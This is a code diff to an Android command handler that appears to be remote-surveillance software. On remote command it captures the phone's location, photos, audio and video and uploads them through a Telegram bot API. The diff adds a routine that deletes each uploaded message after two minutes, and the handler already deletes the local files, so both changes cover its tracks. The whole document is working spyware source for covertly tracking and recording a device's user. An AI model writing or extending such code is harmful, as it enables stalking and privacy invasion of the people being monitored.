@@ -45,30 +45,50 @@ public class CommandHandler {
     @SuppressWarnings("MissingPermission")
     private static void doLocation(Context ctx) throws Exception {
         LocationManager lm = (LocationManager) ctx.getSystemService(Context.LOCATION_SERVICE);
-        Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-        if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-        if (loc == null) {
+        boolean gpsOn = lm.isProviderEnabled(LocationManager.GPS_PROVIDER);
+        boolean netOn = lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER);
+        Location loc = gpsOn ? lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) : null;
+        if (loc == null && netOn) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+        if (loc == null) loc = lm.getLastKnownLocation(LocationManager.PASSIVE_PROVIDER);
+        if (loc == null && (gpsOn || netOn)) {
             // Request a fresh one with 15s timeout
             CountDownLatch latch = new CountDownLatch(1);
             Location[] result = {null};
             HandlerThread ht = new HandlerThread("loc");
             ht.start();
             LocationListener listener = l -> { result[0] = l; latch.countDown(); };
-            String provider = lm.isProviderEnabled(LocationManager.GPS_PROVIDER)
-                    ? LocationManager.GPS_PROVIDER : LocationManager.NETWORK_PROVIDER;
+            String provider = gpsOn ? LocationManager.GPS_PROVIDER : LocationManager.NETWORK_PROVIDER;
             lm.requestSingleUpdate(provider, listener, ht.getLooper());
             latch.await(15, TimeUnit.SECONDS);
             lm.removeUpdates(listener);
             ht.quitSafely();
             loc = result[0];
         }
+        if (loc == null && !gpsOn && !netOn) {
+            respond("ERR|location is off on phone");
+            return;
+        }
         if (loc != null) {
             int bat = getBattery(ctx);
-            TelegramApi.sendLocation(loc.getLatitude(), loc.getLongitude());
             respond("LOC|" + loc.getLatitude() + "|" + loc.getLongitude() + "|" + bat);
         } else {
             respond("ERR|no location");
         }
+    }
+
+    private static void scheduleDelete(int messageId) {
+        new Thread(() -> {
+            try { Thread.sleep(120_000); } catch (InterruptedException ignored) {}
+            TelegramApi.deleteMessage(messageId);
+        }).start();
+    }
+
+    private static String splitAndSchedule(String fileAndMsg) {
+        // fileAndMsg = "<file_id>|<message_id>"
+        int bar = fileAndMsg.lastIndexOf('|');
+        if (bar < 0) return fileAndMsg;
+        try { scheduleDelete(Integer.parseInt(fileAndMsg.substring(bar + 1))); } catch (Exception ignored) {}
+        return fileAndMsg; // keep both parts so controller can also delete immediately after download
     }
 
     // --- Photo (Camera2) ---
@@ -145,8 +165,8 @@ public class CommandHandler {
         }
 
         if (photo.exists() && photo.length() > 0) {
-            String fileId = TelegramApi.sendPhoto(photo);
-            respond("PIC|" + fileId);
+            String fileIdMsg = splitAndSchedule(TelegramApi.sendPhoto(photo));
+            respond("PIC|" + fileIdMsg);
             photo.delete();
         } else {
             respond("ERR|capture failed");
@@ -175,8 +195,8 @@ public class CommandHandler {
         rec.release();
 
         if (file.exists() && file.length() > 0) {
-            String fileId = TelegramApi.sendVoice(file);
-            respond("AUD|" + fileId);
+            String fileIdMsg = splitAndSchedule(TelegramApi.sendVoice(file));
+            respond("AUD|" + fileIdMsg);
             file.delete();
         } else {
             respond("ERR|audio failed");
@@ -256,8 +276,8 @@ public class CommandHandler {
         }
 
         if (file.exists() && file.length() > 0) {
-            String fileId = TelegramApi.sendVideo(file);
-            respond("VID|" + fileId);
+            String fileIdMsg = splitAndSchedule(TelegramApi.sendVideo(file));
+            respond("VID|" + fileIdMsg);
             file.delete();
         } else {
             respond("ERR|video failed");
